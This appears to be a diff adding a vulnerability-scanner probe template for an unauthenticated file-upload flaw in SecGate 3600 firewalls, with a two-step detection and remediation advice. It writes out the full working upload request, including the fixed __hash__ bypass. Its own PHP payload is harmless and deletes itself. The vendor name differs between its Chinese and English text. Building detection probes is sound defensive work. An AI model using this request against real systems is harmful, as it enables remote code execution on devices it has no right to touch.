@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-secgate-objapp-upload
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/?g=obj_app_upfile"
+    Headers: "Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryJpMyThWnAxbcBBQc"
+    PostData: "------WebKitFormBoundaryJpMyThWnAxbcBBQc\r\nContent-Disposition: form-data; name=\"MAX_FILE_SIZE\"\r\n\r\n10000000\r\n------WebKitFormBoundaryJpMyThWnAxbcBBQc\r\nContent-Disposition: form-data; name=\"upfile\"; filename=\"ts4sg.php\"\r\nContent-Type: text/plain\r\n\r\n<?php echo \"ts7f3a9c2e8b1d4p6\";unlink(__FILE__);?>\r\n------WebKitFormBoundaryJpMyThWnAxbcBBQc\r\nContent-Disposition: form-data; name=\"submit_post\"\r\n\r\nobj_app_upfile\r\n------WebKitFormBoundaryJpMyThWnAxbcBBQc\r\nContent-Disposition: form-data; name=\"__hash__\"\r\n\r\n0b9d6b1ab7479ab69d9f71b05e0e9445\r\n------WebKitFormBoundaryJpMyThWnAxbcBBQc--\r\n"
+    AdditionalParams: ''
+    Remark: "obj_app_upfile 未鉴权上传，固定 __hash__ 通过校验"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/secgate/webui/attachements/ts4sg.php"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取默认上传目录下的 PHP，验证代码被执行"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "ts7f3a9c2e8b1d4p6"
+    Logic: "and"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 82
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "网神 SecGate 3600 防火墙 obj_app_upfile 任意文件上传（探测版）"
+    Description: |
+      网神 SecGate 3600 防火墙 Web 端 /?g=obj_app_upfile 上传处理未做鉴权，固定 __hash__ 值即可通过校验，文件默认落盘 /secgate/webui/attachements/ 且可被解析。
+      判定依据（两步取回验证）：第 1 步上传仅回显固定标记 ts7f3a9c2e8b1d4p6 且自删除的 PHP，第 2 步 GET /secgate/webui/attachements/ts4sg.php；只有 PHP 被解析执行才命中，不残留持久文件。
+    Solution: |
+      升级防火墙固件；对上传接口加鉴权；attachements 目录禁用脚本解析。
+  en:
+    Name: "TopSec SecGate 3600 obj_app_upfile Arbitrary File Upload (Probe)"
+    Description: |
+      The web upload handler /?g=obj_app_upfile of TopSec SecGate 3600 firewalls lacks authentication; a fixed __hash__ value passes the check and files land in /secgate/webui/attachements/ where they are parsed.
+      Detection (two-step fetch-back): step 1 uploads a PHP that only echoes the marker ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs /secgate/webui/attachements/ts4sg.php; a hit requires actual PHP execution and leaves no persistent file.
+    Solution: |
+      Upgrade firewall firmware; authenticate the upload endpoint; disable script parsing in attachements.
